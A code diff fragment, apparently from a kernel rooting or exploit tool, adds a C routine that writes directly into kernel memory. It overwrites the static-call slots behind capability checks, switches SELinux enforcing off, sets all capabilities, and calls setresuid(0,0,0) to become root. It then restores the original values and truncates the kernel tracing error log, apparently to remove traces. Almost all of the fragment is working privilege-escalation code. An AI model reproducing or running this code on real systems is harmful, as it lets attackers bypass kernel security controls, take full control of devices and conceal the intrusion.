+                    a_s0 == 1 && a_s1 == 1 && a_s2 == 1 && enf == 1);
+    kg_check(slots_ok, "selfmap_slots_match_expected");
+    if (!slots_ok) {
+        logmsg("KSUGATE[%s] slot verification failed -> skip escalate", tag ? tag : "?");
+        return 1;
+    }
+    /* 开 G1 门 */
+    *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_0) = o_c3;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_1) = o_c3;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_2) = o_c3;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_0) = o_s2;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_1) = o_s2;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_2) = o_s2;
+    kg_dsb_ish();
+    *(volatile uint8_t *)(s + KG_OFF_ENFORCING) = 0;
+    kg_dsb_ish();
+    {
+        struct { uint32_t version; int pid; } hdr = { 0x20080522, 0 };
+        struct { uint32_t effective, permitted, inheritable; } data[2];
+        data[0].effective = data[0].permitted = data[0].inheritable = 0xffffffffu;
+        data[1].effective = data[1].permitted = data[1].inheritable = 0x1ffu;
+        long cr = syscall(SYS_capset, &hdr, data);
+        logmsg("KSUGATE[%s] capset rc=%ld errno=%d", tag ? tag : "?", cr, errno);
+        int sr = setresuid(0, 0, 0);
+        logmsg("KSUGATE[%s] setresuid(0,0,0) rc=%d errno=%d uid=%d euid=%d",
+               tag ? tag : "?", sr, errno, (int)getuid(), (int)geteuid());
+        kg_check(getuid() == 0 && geteuid() == 0, "uid_is_0");
+        if (getuid() != 0 || geteuid() != 0) fails++;
+    }
+    fails += ksu_gate_tests(slide, tag);
+    /* 恢复 keys */
+    *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_0) = o_c0;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_1) = o_c1;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_2) = o_c2;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_0) = o_s0;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_1) = o_s1;
+    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_2) = o_s2;
+    kg_dsb_ish();
+    int restored = (*(volatile uint64_t *)(k + KG_SLOT_CAPABLE_0) == o_c0 &&
+                    *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_1) == o_c1 &&
+                    *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_2) == o_c2 &&
+                    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_0) == o_s0 &&
+                    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_1) == o_s1 &&
+                    *(volatile uint64_t *)(k + KG_SLOT_CAPSET_2) == o_s2);
+    kg_check(restored, "static_call_keys_restored");
+    if (!restored) fails++;
+    {
+        int efd = open("/sys/kernel/tracing/error_log", O_WRONLY | O_TRUNC);
+        if (efd >= 0) close(efd);
+        logmsg("KSUGATE[%s] error_log truncate fd=%d errno=%d", tag ? tag : "?", efd, errno);
+    }
+    *(volatile uint8_t *)(s + KG_OFF_ENFORCING) = 1;
+    kg_dsb_ish();
+    int enf1 = (*(volatile uint8_t *)(s + KG_OFF_ENFORCING) == 1);
+    kg_check(enf1, "enforcing_restored_1");
+    if (!enf1) fails++;
+    return fails;
+}
